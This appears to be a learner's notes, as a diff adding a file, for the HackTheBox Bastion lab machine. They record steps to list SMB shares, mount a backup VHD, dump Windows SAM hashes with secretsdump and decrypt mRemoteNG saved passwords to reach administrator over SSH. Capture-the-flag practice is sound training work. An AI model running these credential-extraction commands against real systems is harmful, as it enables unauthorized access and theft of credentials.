@@ -1,0 +1,98 @@
+On machine Bastion - HackTheBox
+
+Mounting VHD Files - [https://medium.com/@klockw3rk/mounting-vhd-file-on-kali-linux-through-remote-share-f2f9542c1f25](https://medium.com/@klockw3rk/mounting-vhd-file-on-kali-linux-through-remote-share-f2f9542c1f25)
+
+## Gaining Access
+- nmap
+- ![[Pasted image 20250506071110.png]]
+- ssh dont have that much exploits available so we will move ahead
+- 445 is samba so it may have some vulnerability but it is hosting 2016 version which is latest so possibility is also low
+- smbclient -L \\\\\\\\ip\\\\
+- ![[Pasted image 20250506071427.png]]
+  Admin, C, IPCs are common ones so backups will be interesting
+- smbclient -L \\\\\\\\ip\\\\ADMIN$
+- nothing happened
+- smbclient -L \\\\\\\\ip\\\\Backups
+- smb terminal recieved
+- ls
+- get note.txt
+- cat note.txt
+- cd WindowsImageBackup\
+- ls
+- cd L4mpje-PC\
+- ls
+- cd "Backup"\
+- ls
+- follow mounting vhd files
+- new tab
+- mkdir backups
+- mount -t cifs -o 'w,username=guest' //ip/Backups backups
+- cd backups\
+- ls
+- new tab
+- cd ..
+- mkdir bastion
+- previous tab
+-  cd WindowsImageBackup\
+- ls
+- cd L4mpje-PC\
+- ls
+- cd "Backup"\
+- ls
+- the correct file is 2nd one with c4. you will know after trial and error
+- bastion tab
+- guestmount -a /root/backups/WindowsImageBackup/L4mpje-PC/Backup/c4file_name -m /dev/sda1 --ro /root/bastion
+- ls
+- its like a c drive of windows
+- explore via file manager
+- hint: find some credentials for samba
+- the correct path is windows > System32 > config
+- here SAM, SECURITY, SYSTEM are the important ones so copy these and paste it in another convenient folder
+- cd SAM/
+- secretsdump.py --help (part of impacket)
+- secretsdump.py -sam SAM -security SECURITY -system SYSTEM LOCAL
+- we got hash for few users and 1 password
+- ssh L4mpje@ip
+- paste new password retrieved
+- shell recieved
+- this is low level user
+- systeminfo
+
+## Exploitation
+- this machine enum process is not normal first carry out normal process if you find anything look into that but its tricky one
+- cd c:\
+- dir
+- cd "Program Files (x86)"
+- dir
+- look at dates
+- some have 2016 which are too old so not that interesting
+- the newer are good
+- we can see mremoteng
+- search for mremoteng exploit on google
+- there is one from rapid7 so we can try that but we are not going metasploit method so we will go manual method
+- read the description from that
+- there is a github of haseeb
+- clone it
+- also a link from cosine security tells where those passwords are stored 
+- hint: it is stored in xml format and in appdata folder
+- on windows terminal
+- cd ..
+- cd L4mpje
+- cd appdata
+- dir
+- cd Roaming
+- dir
+- cd memoteNG
+- dir
+- type confCons.xml
+- copy the full file
+- come in kali 
+- paste it in a file conf.xml
+- python3 mremote_decrypt.py -f conf.xml
+- failed
+- copy just the passwordhash
+- python3 mremote_decrypt.py -s password_hash
+- pasword recieved
+- ssh administrator@ip
+- paste password
+- shell recieved
